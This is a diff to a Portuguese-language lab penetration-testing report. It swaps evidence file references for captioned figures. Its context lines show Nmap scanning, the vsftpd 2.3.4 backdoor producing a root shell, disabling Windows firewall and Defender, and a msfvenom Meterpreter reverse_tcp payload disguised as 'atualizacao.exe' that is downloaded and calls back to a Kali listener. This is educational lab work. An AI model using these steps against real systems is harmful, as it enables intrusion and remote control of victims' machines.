@@ -95,7 +95,9 @@ A conectividade entre atacante e alvo foi validada a partir do Kali com um teste
 ping -c 3 192.168.10.10
 ```
 
-Evidência: `evidencias/cenario1/01-ping-conectividade.png`
+![Teste de conectividade por ping entre o Kali e o alvo Linux](evidencias/cenario1/01-ping-conectividade.png)
+
+*Figura 1. Teste de conectividade (ping) entre o Kali e o alvo Linux na rede isolada.*
 
 ## 4. Cenário 1. Comprometimento de Infraestrutura Linux (Metasploitable)
 
@@ -109,7 +111,9 @@ A varredura de portas, versões de serviço e detecção de sistema operacional 
 sudo nmap -sV -O -n 192.168.10.10
 ```
 
-Evidência: `evidencias/cenario1/02-nmap-scan.png`
+![Varredura Nmap do alvo Linux](evidencias/cenario1/02-nmap-scan.png)
+
+*Figura 2. Varredura Nmap de portas e versões no alvo Metasploitable.*
 
 A varredura retornou vinte e três portas abertas, a maioria executando versões antigas de serviços. O sistema operacional foi identificado como Linux com kernel da série 2.6. Os serviços de maior relevância para a análise estão consolidados na tabela a seguir.
 
@@ -141,7 +145,9 @@ A demonstração foi conduzida de forma controlada a partir do Kali, acionando o
 
 Estabelecida a conexão com o serviço FTP na porta 21, o servidor respondeu com a saudação `220 (vsFTPd 2.3.4)`, confirmando a versão vulnerável. O envio de credenciais que acionam o gatilho do backdoor faz o serviço passar a escutar em uma porta secundária, à qual se conecta em seguida.
 
-Evidência: `evidencias/cenario1/03-exploit-sessao-root.png`
+![Shell interativo obtido no alvo Linux](evidencias/cenario1/03-exploit-sessao-root.png)
+
+*Figura 3. Acionamento do backdoor do vsftpd 2.3.4 e shell interativo no alvo.*
 
 A conexão abriu um shell interativo no sistema alvo, sem solicitação de autenticação, caracterizando o comprometimento total daquela máquina virtual de laboratório.
 
@@ -172,7 +178,9 @@ eth0      Link encap:Ethernet  HWaddr 08:00:27:88:53:2c
           UP BROADCAST RUNNING MULTICAST  MTU:1500  Metric:1
 ```
 
-Evidência: `evidencias/cenario1/04-pos-exploracao.png`
+![Pós-exploração no alvo Linux](evidencias/cenario1/04-pos-exploracao.png)
+
+*Figura 4. Pós-exploração no alvo Linux: id, whoami, hostname e ifconfig.*
 
 O comando `id` retornou UID igual a zero, o que comprova o comprometimento total do alvo, uma vez que o acesso foi obtido já no nível máximo de privilégio do sistema. O comando `hostname` retornou `metasploitable` e o `ifconfig` apresentou o endereço `192.168.10.10` na interface `eth0`, confirmando que o shell estava em execução dentro da máquina virtual alvo e não na estação atacante.
 
@@ -182,7 +190,9 @@ O comando `id` retornou UID igual a zero, o que comprova o comprometimento total
 
 A conectividade entre a estação atacante e o alvo foi previamente confirmada por teste de ping a partir do próprio Windows em direção ao Kali, com os quatro pacotes respondidos sem perda.
 
-Evidência: `evidencias/cenario2/00-ping-rede-isolada.png`
+![Teste de ping do Windows para o Kali](evidencias/cenario2/00-ping-rede-isolada.png)
+
+*Figura 5. Teste de conectividade do alvo Windows para o Kali na rede isolada.*
 
 ### 5.1 Preparação do Alvo
 
@@ -194,7 +204,13 @@ netsh advfirewall set allprofiles state off
 
 Em seguida, pela central de Segurança do Windows, foram desativadas a proteção contra violação, a proteção em tempo real, a proteção fornecida pela nuvem e o envio automático de amostras do Microsoft Defender. A desativação da proteção contra violação foi feita em primeiro lugar, pois sem isso as demais seriam reativadas automaticamente.
 
-Evidências: `evidencias/cenario2/01b-defender-tamper-off.png` (desativação da proteção contra violação) e `evidencias/cenario2/01-defender-desativado.png` (demais proteções do Defender desativadas).
+![Proteção contra violação desativada](evidencias/cenario2/01b-defender-tamper-off.png)
+
+*Figura 6. Desativação da proteção contra violação do Microsoft Defender.*
+
+![Demais proteções do Defender desativadas](evidencias/cenario2/01-defender-desativado.png)
+
+*Figura 7. Demais proteções do Microsoft Defender desativadas no alvo de laboratório.*
 
 ### 5.2 Reconhecimento e Varredura
 
@@ -204,7 +220,9 @@ O alvo foi submetido a varredura a partir do Kali.
 sudo nmap -sV -O -n -Pn 192.168.10.30
 ```
 
-Evidência: `evidencias/cenario2/02-nmap-windows.png`
+![Varredura Nmap do alvo Windows](evidencias/cenario2/02-nmap-windows.png)
+
+*Figura 8. Varredura Nmap do alvo Windows, com todas as portas filtradas.*
 
 A varredura retornou todas as mil portas analisadas em estado filtrado, sem resposta, indicando que a estação não expunha serviços de rede exploráveis de forma direta. Esse resultado determinou a estratégia de estudo descrita a seguir.
 
@@ -228,7 +246,9 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.10.20 LPORT=4444 -
 
 A geração produziu um executável de 7680 bytes.
 
-Evidência: `evidencias/cenario2/03-msfvenom-payload.png`
+![Geração do artefato com msfvenom](evidencias/cenario2/03-msfvenom-payload.png)
+
+*Figura 9. Geração do artefato executável com o msfvenom.*
 
 ### 5.5 Entrega e Execução
 
@@ -244,7 +264,9 @@ A partir do navegador da estação Windows, o arquivo foi obtido pelo endereço 
 http://192.168.10.20:8000/atualizacao.exe
 ```
 
-Evidência: `evidencias/cenario2/03b-download-artefato.png`
+![Download do artefato na estação Windows](evidencias/cenario2/03b-download-artefato.png)
+
+*Figura 10. Download do artefato na estação Windows a partir do servidor HTTP do Kali.*
 
 Antes da execução, foi preparado no Kali o ouvinte responsável por receber a conexão de retorno, por meio do módulo multi/handler do Metasploit, configurado com os mesmos parâmetros do payload.
 
@@ -259,7 +281,9 @@ run
 
 Com o ouvinte ativo, o artefato foi executado na estação Windows. No mesmo instante o Kali recebeu a conexão de retorno e estabeleceu uma sessão Meterpreter interativa com o alvo.
 
-Evidência: `evidencias/cenario2/04-meterpreter-sessao.png`
+![Sessão Meterpreter estabelecida](evidencias/cenario2/04-meterpreter-sessao.png)
+
+*Figura 11. Sessão Meterpreter interativa estabelecida com o alvo Windows.*
 
 ### 5.6 Pós-exploração
 
@@ -293,7 +317,9 @@ IPv4 Address    : 192.168.10.30
 IPv4 Netmask    : 255.255.255.0
 ```
 
-Evidência: `evidencias/cenario2/05-pos-exploracao-windows.png`
+![Pós-exploração no alvo Windows](evidencias/cenario2/05-pos-exploracao-windows.png)
+
+*Figura 12. Pós-exploração no Windows: sysinfo, getuid e ipconfig.*
 
 O comando `sysinfo` confirmou a identidade e a versão do sistema operacional comprometido. O comando `getuid` indicou que a sessão foi obtida no contexto do usuário `VM User` da estação. O comando `ipconfig` apresentou o endereço `192.168.10.30` na interface de rede, confirmando que a sessão correspondia à máquina virtual alvo pretendida.
 
